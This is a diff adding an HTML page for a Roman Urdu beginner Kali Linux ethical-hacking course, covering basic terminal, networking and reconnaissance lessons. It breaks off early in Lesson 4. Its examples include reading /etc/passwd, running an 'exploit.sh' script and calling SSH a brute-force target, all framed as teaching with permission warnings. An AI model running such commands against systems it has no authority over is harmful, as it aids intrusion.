@@ -1,0 +1,1436 @@
+<!DOCTYPE html>
+<html lang="ur" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Kali Linux - 7 Complete Lessons by CSK4</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&family=Exo+2:wght@300;400;600&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --green: #00ff41;
+    --green-dim: #00aa2a;
+    --green-dark: #003d0f;
+    --black: #0a0a0a;
+    --dark: #0d1117;
+    --card: #111820;
+    --border: #1a2a1a;
+    --accent: #ff6b00;
+    --red: #ff3333;
+    --cyan: #00d4ff;
+    --text: #c8e6c9;
+    --muted: #4a7a4a;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--black);
+    color: var(--text);
+    font-family: 'Exo 2', sans-serif;
+    overflow-x: hidden;
+    cursor: default;
+  }
+
+  /* Scanline effect */
+  body::before {
+    content: '';
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,65,0.015) 2px,
+      rgba(0,255,65,0.015) 4px
+    );
+    pointer-events: none;
+    z-index: 9999;
+  }
+
+  /* Header */
+  header {
+    background: linear-gradient(135deg, #050d05 0%, #0a1a0a 50%, #050d05 100%);
+    border-bottom: 2px solid var(--green);
+    padding: 0;
+    position: sticky;
+    top: 0;
+    z-index: 100;
+    box-shadow: 0 0 30px rgba(0,255,65,0.3);
+  }
+
+  .header-inner {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 12px 24px;
+    max-width: 1400px;
+    margin: 0 auto;
+  }
+
+  .logo {
+    font-family: 'Orbitron', monospace;
+    font-size: 1.4rem;
+    font-weight: 900;
+    color: var(--green);
+    text-shadow: 0 0 20px var(--green);
+    letter-spacing: 3px;
+  }
+
+  .logo span { color: var(--accent); }
+
+  .header-subtitle {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    color: var(--muted);
+    text-align: center;
+  }
+
+  .status-bar {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--green);
+    text-align: right;
+  }
+
+  .blink { animation: blink 1s step-end infinite; }
+  @keyframes blink { 0%,100%{opacity:1} 50%{opacity:0} }
+
+  /* Hero */
+  .hero {
+    background: radial-gradient(ellipse at center, #0a2010 0%, #050d05 60%, #000 100%);
+    padding: 60px 24px 40px;
+    text-align: center;
+    position: relative;
+    overflow: hidden;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .hero::after {
+    content: '';
+    position: absolute;
+    top: -50%;
+    left: -50%;
+    width: 200%;
+    height: 200%;
+    background: conic-gradient(from 0deg, transparent 0deg, rgba(0,255,65,0.03) 60deg, transparent 120deg);
+    animation: rotate 20s linear infinite;
+  }
+  @keyframes rotate { to { transform: rotate(360deg); } }
+
+  .hero-title {
+    font-family: 'Orbitron', monospace;
+    font-size: clamp(1.8rem, 5vw, 3.5rem);
+    font-weight: 900;
+    color: var(--green);
+    text-shadow: 0 0 40px var(--green), 0 0 80px rgba(0,255,65,0.3);
+    line-height: 1.1;
+    position: relative;
+    z-index: 1;
+    margin-bottom: 16px;
+  }
+
+  .hero-subtitle {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1rem;
+    color: var(--cyan);
+    margin-bottom: 8px;
+    position: relative;
+    z-index: 1;
+  }
+
+  .hero-urdu {
+    font-size: 1.2rem;
+    color: var(--muted);
+    position: relative;
+    z-index: 1;
+    margin-bottom: 30px;
+  }
+
+  .lesson-nav {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 8px;
+    justify-content: center;
+    position: relative;
+    z-index: 1;
+    max-width: 900px;
+    margin: 0 auto;
+  }
+
+  .nav-btn {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    padding: 8px 14px;
+    background: transparent;
+    border: 1px solid var(--green-dim);
+    color: var(--green-dim);
+    cursor: pointer;
+    border-radius: 2px;
+    transition: all 0.2s;
+    letter-spacing: 1px;
+  }
+
+  .nav-btn:hover, .nav-btn.active {
+    background: rgba(0,255,65,0.15);
+    border-color: var(--green);
+    color: var(--green);
+    box-shadow: 0 0 10px rgba(0,255,65,0.3);
+  }
+
+  /* Main layout */
+  .main {
+    max-width: 1100px;
+    margin: 0 auto;
+    padding: 40px 24px;
+  }
+
+  /* Lesson sections */
+  .lesson {
+    display: none;
+    animation: fadeIn 0.4s ease;
+  }
+  .lesson.active { display: block; }
+  @keyframes fadeIn { from{opacity:0;transform:translateY(10px)} to{opacity:1;transform:translateY(0)} }
+
+  .lesson-header {
+    display: flex;
+    align-items: center;
+    gap: 16px;
+    margin-bottom: 30px;
+    padding: 20px 24px;
+    background: linear-gradient(135deg, #0a1a0a, #050d05);
+    border: 1px solid var(--green);
+    border-left: 4px solid var(--green);
+    box-shadow: 0 0 20px rgba(0,255,65,0.15), inset 0 0 20px rgba(0,255,65,0.05);
+  }
+
+  .lesson-num {
+    font-family: 'Orbitron', monospace;
+    font-size: 2.5rem;
+    font-weight: 900;
+    color: var(--green);
+    text-shadow: 0 0 20px var(--green);
+    line-height: 1;
+    min-width: 60px;
+  }
+
+  .lesson-meta h2 {
+    font-family: 'Orbitron', monospace;
+    font-size: 1.3rem;
+    font-weight: 700;
+    color: var(--green);
+    margin-bottom: 4px;
+  }
+
+  .lesson-meta p {
+    font-size: 0.9rem;
+    color: var(--muted);
+    font-family: 'Share Tech Mono', monospace;
+  }
+
+  /* Cards */
+  .card {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 24px;
+    margin-bottom: 20px;
+    position: relative;
+  }
+
+  .card::before {
+    content: '';
+    position: absolute;
+    top: 0; left: 0;
+    width: 3px; height: 100%;
+    background: var(--green-dim);
+  }
+
+  .card h3 {
+    font-family: 'Orbitron', monospace;
+    font-size: 1rem;
+    color: var(--cyan);
+    margin-bottom: 14px;
+    letter-spacing: 2px;
+    text-transform: uppercase;
+  }
+
+  .card p, .card li {
+    font-size: 0.95rem;
+    line-height: 1.7;
+    color: var(--text);
+    margin-bottom: 8px;
+  }
+
+  .card ul, .card ol {
+    padding-left: 20px;
+  }
+
+  .card li { margin-bottom: 6px; }
+
+  /* Command blocks */
+  .cmd-block {
+    background: #050d05;
+    border: 1px solid var(--green-dark);
+    border-left: 3px solid var(--green);
+    border-radius: 4px;
+    padding: 16px 20px;
+    margin: 12px 0;
+    font-family: 'Share Tech Mono', monospace;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .cmd-block::before {
+    content: '$ ';
+    color: var(--green);
+    font-weight: bold;
+  }
+
+  .cmd-block.no-prefix::before { content: ''; }
+
+  .cmd-block .cmd {
+    color: #00ff41;
+    font-size: 0.9rem;
+    word-break: break-all;
+  }
+
+  .cmd-block .comment {
+    color: var(--muted);
+    font-size: 0.8rem;
+    display: block;
+    margin-top: 4px;
+  }
+
+  .cmd-copy {
+    position: absolute;
+    top: 8px;
+    right: 8px;
+    background: rgba(0,255,65,0.1);
+    border: 1px solid var(--green-dim);
+    color: var(--green-dim);
+    padding: 3px 8px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    cursor: pointer;
+    border-radius: 2px;
+    transition: all 0.2s;
+  }
+  .cmd-copy:hover { background: rgba(0,255,65,0.25); color: var(--green); }
+
+  /* Info boxes */
+  .info-box {
+    padding: 14px 18px;
+    border-radius: 4px;
+    margin: 12px 0;
+    font-size: 0.9rem;
+    line-height: 1.6;
+    border-left: 3px solid;
+  }
+
+  .info-box.tip { background: rgba(0,212,255,0.08); border-color: var(--cyan); color: var(--cyan); }
+  .info-box.warn { background: rgba(255,107,0,0.08); border-color: var(--accent); color: var(--accent); }
+  .info-box.danger { background: rgba(255,51,51,0.08); border-color: var(--red); color: #ff8080; }
+  .info-box.success { background: rgba(0,255,65,0.08); border-color: var(--green); color: var(--green); }
+
+  .info-box strong { font-weight: 600; }
+
+  /* Table */
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    margin: 12px 0;
+  }
+
+  th {
+    background: rgba(0,255,65,0.1);
+    color: var(--green);
+    padding: 10px 14px;
+    text-align: left;
+    border: 1px solid var(--border);
+    letter-spacing: 1px;
+  }
+
+  td {
+    padding: 9px 14px;
+    border: 1px solid var(--border);
+    color: var(--text);
+    vertical-align: top;
+  }
+
+  tr:nth-child(even) td { background: rgba(0,255,65,0.03); }
+  tr:hover td { background: rgba(0,255,65,0.07); }
+
+  td.green { color: var(--green); }
+  td.cyan { color: var(--cyan); }
+  td.orange { color: var(--accent); }
+
+  /* Badge */
+  .badge {
+    display: inline-block;
+    padding: 3px 10px;
+    border-radius: 2px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    letter-spacing: 1px;
+    margin-right: 6px;
+    margin-bottom: 4px;
+  }
+  .badge.green { background: rgba(0,255,65,0.15); color: var(--green); border: 1px solid var(--green-dim); }
+  .badge.orange { background: rgba(255,107,0,0.15); color: var(--accent); border: 1px solid var(--accent); }
+  .badge.red { background: rgba(255,51,51,0.15); color: var(--red); border: 1px solid var(--red); }
+  .badge.cyan { background: rgba(0,212,255,0.15); color: var(--cyan); border: 1px solid var(--cyan); }
+
+  /* Grid */
+  .grid-2 {
+    display: grid;
+    grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+    gap: 16px;
+    margin-bottom: 20px;
+  }
+
+  /* Progress */
+  .progress-wrap {
+    display: flex;
+    gap: 6px;
+    margin-bottom: 30px;
+    flex-wrap: wrap;
+  }
+
+  .prog-dot {
+    width: 12px; height: 12px;
+    border-radius: 50%;
+    background: var(--border);
+    border: 1px solid var(--muted);
+    cursor: pointer;
+    transition: all 0.3s;
+  }
+
+  .prog-dot.done {
+    background: var(--green);
+    box-shadow: 0 0 8px var(--green);
+    border-color: var(--green);
+  }
+
+  /* Footer nav */
+  .lesson-nav-bottom {
+    display: flex;
+    justify-content: space-between;
+    margin-top: 30px;
+    gap: 12px;
+    flex-wrap: wrap;
+  }
+
+  .btn-nav {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    padding: 12px 24px;
+    background: transparent;
+    border: 1px solid var(--green);
+    color: var(--green);
+    cursor: pointer;
+    border-radius: 2px;
+    transition: all 0.2s;
+    letter-spacing: 1px;
+  }
+
+  .btn-nav:hover {
+    background: rgba(0,255,65,0.15);
+    box-shadow: 0 0 15px rgba(0,255,65,0.3);
+  }
+
+  .btn-nav:disabled {
+    opacity: 0.3;
+    cursor: not-allowed;
+  }
+
+  /* Section divider */
+  .divider {
+    border: none;
+    border-top: 1px solid var(--border);
+    margin: 24px 0;
+  }
+
+  /* Footer */
+  footer {
+    background: #050d05;
+    border-top: 1px solid var(--border);
+    padding: 20px 24px;
+    text-align: center;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    color: var(--muted);
+  }
+
+  footer span { color: var(--green); }
+
+  @media (max-width: 600px) {
+    .header-inner { flex-direction: column; gap: 8px; }
+    .lesson-header { flex-direction: column; }
+    .lesson-num { font-size: 1.8rem; }
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="header-inner">
+    <div class="logo">CSK<span>4</span></div>
+    <div class="header-subtitle">
+      KALI LINUX ETHICAL HACKING COURSE<br>
+      <span style="color:var(--muted)">7 Complete Lessons — Basim Bin Malik</span>
+    </div>
+    <div class="status-bar">
+      SYSTEM: ONLINE<br>
+      <span class="blink">▮</span> KALI 2024.1
+    </div>
+  </div>
+</header>
+
+<div class="hero">
+  <div class="hero-title">KALI LINUX<br>MASTER COURSE</div>
+  <div class="hero-subtitle">// 7 COMPLETE LESSONS — ETHICAL HACKING & PENETRATION TESTING //</div>
+  <div class="hero-urdu">Sab kuch Roman Urdu mein — Beginners se Advanced tak</div>
+  <div class="lesson-nav">
+    <button class="nav-btn active" onclick="showLesson(1)">L-01: Intro</button>
+    <button class="nav-btn" onclick="showLesson(2)">L-02: Linux Basics</button>
+    <button class="nav-btn" onclick="showLesson(3)">L-03: Networking</button>
+    <button class="nav-btn" onclick="showLesson(4)">L-04: Scanning</button>
+    <button class="nav-btn" onclick="showLesson(5)">L-05: WiFi Hacking</button>
+    <button class="nav-btn" onclick="showLesson(6)">L-06: Web Hacking</button>
+    <button class="nav-btn" onclick="showLesson(7)">L-07: Reporting</button>
+  </div>
+</div>
+
+<div class="main">
+
+  <!-- PROGRESS -->
+  <div style="margin-bottom:16px;font-family:'Share Tech Mono',monospace;font-size:0.75rem;color:var(--muted)">
+    PROGRESS: <span id="prog-label">1/7</span>
+  </div>
+  <div class="progress-wrap" id="progress-dots">
+    <div class="prog-dot done" onclick="showLesson(1)" title="Lesson 1"></div>
+    <div class="prog-dot" onclick="showLesson(2)" title="Lesson 2"></div>
+    <div class="prog-dot" onclick="showLesson(3)" title="Lesson 3"></div>
+    <div class="prog-dot" onclick="showLesson(4)" title="Lesson 4"></div>
+    <div class="prog-dot" onclick="showLesson(5)" title="Lesson 5"></div>
+    <div class="prog-dot" onclick="showLesson(6)" title="Lesson 6"></div>
+    <div class="prog-dot" onclick="showLesson(7)" title="Lesson 7"></div>
+  </div>
+
+  <!-- ===== LESSON 1 ===== -->
+  <div class="lesson active" id="lesson-1">
+    <div class="lesson-header">
+      <div class="lesson-num">01</div>
+      <div class="lesson-meta">
+        <h2>KALI LINUX KYA HAI? — Introduction</h2>
+        <p>// Ethical Hacking basics, Kali ka overview, Installation</p>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🔐 Kali Linux Kya Hai?</h3>
+      <p>Kali Linux ek <strong style="color:var(--green)">Debian-based Linux distribution</strong> hai jo specifically <strong>Penetration Testing</strong> aur <strong>Ethical Hacking</strong> ke liye banaya gaya hai. Isko <strong>Offensive Security</strong> company maintain karti hai.</p>
+      <p>Isme 600+ pre-installed security tools hain — jaise Nmap, Metasploit, Wireshark, Aircrack-ng, Burp Suite, etc.</p>
+      <div class="info-box success">
+        <strong>✓ Ethical Hacking:</strong> Kisi ki permission se uske system ko test karna. Ye legal aur professional kaam hai.
+      </div>
+      <div class="info-box danger">
+        <strong>⚠ Illegal Hacking:</strong> Bina permission ke kisi ka system hack karna crime hai — Pakistan me bhi, globally bhi.
+      </div>
+    </div>
+
+    <div class="grid-2">
+      <div class="card">
+        <h3>📊 Hacking Types</h3>
+        <table>
+          <tr><th>Type</th><th>Matlab</th></tr>
+          <tr><td class="green">White Hat</td><td>Ethical Hacker — legal</td></tr>
+          <tr><td class="orange">Grey Hat</td><td>Beech mein — sometimes legal</td></tr>
+          <tr><td style="color:var(--red)">Black Hat</td><td>Criminal hacker — illegal</td></tr>
+        </table>
+      </div>
+      <div class="card">
+        <h3>🛠 Kali Kahan Run Karte Hain?</h3>
+        <ul>
+          <li><span class="badge cyan">VirtualBox</span> VM mein (recommended beginners)</li>
+          <li><span class="badge green">VMware</span> Professional use</li>
+          <li><span class="badge orange">Bare Metal</span> Direct install</li>
+          <li><span class="badge green">USB Boot</span> Live mode</li>
+          <li><span class="badge cyan">WSL2</span> Windows ke andar</li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>⚙️ Kali Install Karne ke Baad Pehle Commands</h3>
+      <p>System update karo — ye sabse pehla kaam hai:</p>
+      <div class="cmd-block">
+        <span class="cmd">sudo apt update && sudo apt upgrade -y</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># System packages update + upgrade karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sudo apt install git curl wget python3 net-tools -y</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Essential tools install karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">uname -a</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Kali ka kernel version dekho</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">lsb_release -a</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Kali Linux version check karo</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🌐 Penetration Testing Phases (Methodology)</h3>
+      <ol>
+        <li><strong style="color:var(--cyan)">Reconnaissance</strong> — Target ke baare mein info gather karna (passive/active)</li>
+        <li><strong style="color:var(--cyan)">Scanning</strong> — Open ports, services, vulnerabilities dhundna</li>
+        <li><strong style="color:var(--cyan)">Exploitation</strong> — Vulnerability ko exploit karna</li>
+        <li><strong style="color:var(--cyan)">Post-Exploitation</strong> — System mein kya kiya ja sakta hai</li>
+        <li><strong style="color:var(--cyan)">Reporting</strong> — Sab kuch document karna</li>
+      </ol>
+      <div class="info-box tip">
+        <strong>💡 CSK4 Tip:</strong> Har step mein permission confirm karo. Lab environment mein practice karo pehle — TryHackMe ya HackTheBox use karo.
+      </div>
+    </div>
+
+    <div class="lesson-nav-bottom">
+      <button class="btn-nav" disabled>◀ PREVIOUS</button>
+      <button class="btn-nav" onclick="showLesson(2)">NEXT: Linux Basics ▶</button>
+    </div>
+  </div>
+
+  <!-- ===== LESSON 2 ===== -->
+  <div class="lesson" id="lesson-2">
+    <div class="lesson-header">
+      <div class="lesson-num">02</div>
+      <div class="lesson-meta">
+        <h2>LINUX BASICS — Terminal Mastery</h2>
+        <p>// File system, essential commands, permissions, navigation</p>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>📁 Linux File System Structure</h3>
+      <table>
+        <tr><th>Directory</th><th>Kya Hota Hai</th></tr>
+        <tr><td class="green">/</td><td>Root — sab kuch yahan se shuru hota hai</td></tr>
+        <tr><td class="green">/home</td><td>User ki files (jaise /home/kali)</td></tr>
+        <tr><td class="green">/root</td><td>Root user ka home folder</td></tr>
+        <tr><td class="green">/etc</td><td>Configuration files</td></tr>
+        <tr><td class="green">/bin</td><td>Basic commands (ls, cp, mv)</td></tr>
+        <tr><td class="green">/var</td><td>Logs, databases, variable data</td></tr>
+        <tr><td class="green">/tmp</td><td>Temporary files (reboot pe delete)</td></tr>
+        <tr><td class="green">/usr</td><td>User programs aur utilities</td></tr>
+      </table>
+    </div>
+
+    <div class="card">
+      <h3>💻 Navigation Commands</h3>
+      <div class="cmd-block">
+        <span class="cmd">pwd</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Present Working Directory — abhi kahan ho</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">ls -la</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Sab files list karo (hidden bhi)</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">cd /home/kali/Desktop</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Directory change karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">cd ..  # Ek folder peeche</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">cd ~   # Home directory pe jao</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+    </div>
+
+    <div class="grid-2">
+      <div class="card">
+        <h3>📝 File Operations</h3>
+        <div class="cmd-block">
+          <span class="cmd">mkdir myfolder</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># New folder banao</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">touch file.txt</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># New file banao</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">cp file.txt /tmp/</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># File copy karo</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">mv file.txt newname.txt</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Rename ya move karo</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">rm -rf myfolder</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># ⚠ Folder delete karo (careful!)</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>📖 File Content Commands</h3>
+        <div class="cmd-block">
+          <span class="cmd">cat /etc/passwd</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># File content dekho</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">less /var/log/syslog</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Scroll karke paro (q = quit)</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">head -20 file.txt</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Pehli 20 lines dekho</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">tail -f /var/log/syslog</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Live log dekho</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">grep "error" logfile.txt</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Word search file mein</span>
+        </div>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🔑 File Permissions (chmod)</h3>
+      <p>Linux mein har file ke 3 permissions hote hain: <strong style="color:var(--cyan)">r (read=4), w (write=2), x (execute=1)</strong></p>
+      <table>
+        <tr><th>Command</th><th>Matlab</th></tr>
+        <tr><td class="green">chmod 777 file.sh</td><td>Sabko sab permissions (dangerous)</td></tr>
+        <tr><td class="green">chmod 755 file.sh</td><td>Owner sab, others sirf read+execute</td></tr>
+        <tr><td class="green">chmod +x script.sh</td><td>Execute permission add karo</td></tr>
+        <tr><td class="green">chown kali:kali file</td><td>File ka owner change karo</td></tr>
+      </table>
+      <div class="cmd-block">
+        <span class="cmd">chmod +x exploit.sh && ./exploit.sh</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Script ko executable banao aur run karo</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>⚡ Power User Tips</h3>
+      <div class="cmd-block">
+        <span class="cmd">history</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Purani commands dekho</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">!!    # Last command dobara run karo</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">command1 | command2</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Pipe — ek ka output dusre ko dedo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">ps aux | grep python</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Running processes mein python dhundo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">kill -9 1234</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Process ID 1234 ko force kill karo</span>
+      </div>
+    </div>
+
+    <div class="lesson-nav-bottom">
+      <button class="btn-nav" onclick="showLesson(1)">◀ PREVIOUS</button>
+      <button class="btn-nav" onclick="showLesson(3)">NEXT: Networking ▶</button>
+    </div>
+  </div>
+
+  <!-- ===== LESSON 3 ===== -->
+  <div class="lesson" id="lesson-3">
+    <div class="lesson-header">
+      <div class="lesson-num">03</div>
+      <div class="lesson-meta">
+        <h2>NETWORKING FUNDAMENTALS</h2>
+        <p>// IP, MAC, Protocols, Network tools in Kali</p>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🌐 Networking Basic Concepts</h3>
+      <table>
+        <tr><th>Term</th><th>Kya Hai</th><th>Example</th></tr>
+        <tr><td class="green">IP Address</td><td>Network identity — har device ka unique address</td><td class="cyan">192.168.1.1</td></tr>
+        <tr><td class="green">MAC Address</td><td>Hardware ka physical address</td><td class="cyan">AA:BB:CC:DD:EE:FF</td></tr>
+        <tr><td class="green">Subnet Mask</td><td>Network ka range batata hai</td><td class="cyan">255.255.255.0 = /24</td></tr>
+        <tr><td class="green">Gateway</td><td>Router ka IP — internet ka darwaza</td><td class="cyan">192.168.1.1</td></tr>
+        <tr><td class="green">DNS</td><td>Domain ko IP mein convert karta hai</td><td class="cyan">8.8.8.8 (Google)</td></tr>
+        <tr><td class="green">Port</td><td>Service ka door number</td><td class="cyan">80=HTTP, 443=HTTPS</td></tr>
+      </table>
+    </div>
+
+    <div class="grid-2">
+      <div class="card">
+        <h3>📡 Network Info Commands</h3>
+        <div class="cmd-block">
+          <span class="cmd">ip addr show</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Apna IP address dekho</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">ip route show</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Routing table dekho</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">ifconfig</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Network interfaces dekho (purana)</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">iwconfig</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Wireless interfaces dekho</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">cat /etc/resolv.conf</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># DNS servers dekho</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>🔍 Connectivity Testing</h3>
+        <div class="cmd-block">
+          <span class="cmd">ping -c 4 google.com</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># 4 ping google ko</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">ping 192.168.1.1</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Router ko ping karo</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">traceroute google.com</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Route trace karo</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">netstat -tuln</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Open ports dekho</span>
+        </div>
+        <div class="cmd-block">
+          <span class="cmd">ss -tuln</span>
+          <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+          <span class="comment"># Modern version netstat ka</span>
+        </div>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🔎 DNS Tools</h3>
+      <div class="cmd-block">
+        <span class="cmd">nslookup google.com</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Domain ka IP pata karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">dig google.com ANY</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># DNS records dekho (A, MX, TXT etc)</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">host -t mx gmail.com</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Mail server records</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">whois google.com</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Domain ki registration info</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🛡 Important Ports — Pen Tester Ko Yaad Hone Chahiyein</h3>
+      <table>
+        <tr><th>Port</th><th>Service</th><th>Relevance</th></tr>
+        <tr><td class="green">21</td><td>FTP</td><td>File transfer — often misconfigured</td></tr>
+        <tr><td class="green">22</td><td>SSH</td><td>Secure remote login — brute force target</td></tr>
+        <tr><td class="green">23</td><td>Telnet</td><td>Unencrypted — very dangerous</td></tr>
+        <tr><td class="green">25</td><td>SMTP</td><td>Email sending</td></tr>
+        <tr><td class="green">80</td><td>HTTP</td><td>Web traffic — unencrypted</td></tr>
+        <tr><td class="green">443</td><td>HTTPS</td><td>Encrypted web</td></tr>
+        <tr><td class="green">3306</td><td>MySQL</td><td>Database — never expose publicly!</td></tr>
+        <tr><td class="green">3389</td><td>RDP</td><td>Windows Remote Desktop</td></tr>
+        <tr><td class="green">8080</td><td>HTTP-Alt</td><td>Proxy / Dev servers</td></tr>
+      </table>
+    </div>
+
+    <div class="lesson-nav-bottom">
+      <button class="btn-nav" onclick="showLesson(2)">◀ PREVIOUS</button>
+      <button class="btn-nav" onclick="showLesson(4)">NEXT: Scanning ▶</button>
+    </div>
+  </div>
+
+  <!-- ===== LESSON 4 ===== -->
+  <div class="lesson" id="lesson-4">
+    <div class="lesson-header">
+      <div class="lesson-num">04</div>
+      <div class="lesson-meta">
+        <h2>SCANNING & RECONNAISSANCE</h2>
+        <p>// Nmap, Netdiscover, Gobuster — Information Gathering</p>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🗺 Reconnaissance Kya Hai?</h3>
+      <p><strong>Recon</strong> matlab target ke baare mein zyada se zyada information gather karna — bina attack kiye. Ye pentest ka <strong>sabse important phase</strong> hai.</p>
+      <div class="grid-2">
+        <div class="info-box tip">
+          <strong>Passive Recon:</strong> Target ko pata nahi chalta — Google, WHOIS, Shodan se info lena
+        </div>
+        <div class="info-box warn">
+          <strong>Active Recon:</strong> Target ke system ko directly probe karna — Nmap, ping scans
+        </div>
+      </div>
+    </div>
+
+    <div class="card">
